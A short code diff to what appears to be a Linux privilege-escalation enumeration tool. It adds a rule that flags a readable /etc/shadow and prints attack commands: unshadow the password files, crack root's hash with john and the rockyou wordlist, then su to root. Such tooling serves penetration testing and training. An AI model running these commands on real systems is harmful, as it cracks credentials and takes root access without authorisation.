@@ -423,7 +423,14 @@ def rule_creds(ev: dict) -> list[Finding]:
     for path in ev.get("creds", []) or []:
         p = path.split()[0]
         base = _basename(p)
-        if base.startswith("id_") or base.endswith(".pem"):
+        if p == "/etc/shadow":
+            out.append(Finding(
+                id="readable-shadow", title="/etc/shadow is readable -> crack the root hash",
+                severity="high", confidence="firm",
+                summary="You can read /etc/shadow; crack root's hash offline, then su.",
+                commands=["unshadow /etc/passwd /etc/shadow > /tmp/h   # or copy both to your box",
+                          "john --wordlist=/usr/share/wordlists/rockyou.txt /tmp/h", "su root"]))
+        elif base.startswith("id_") or base.endswith(".pem"):
             out.append(Finding(
                 id=f"cred-key-{base}", title=f"readable private key: {p}",
                 severity="medium", confidence="likely",
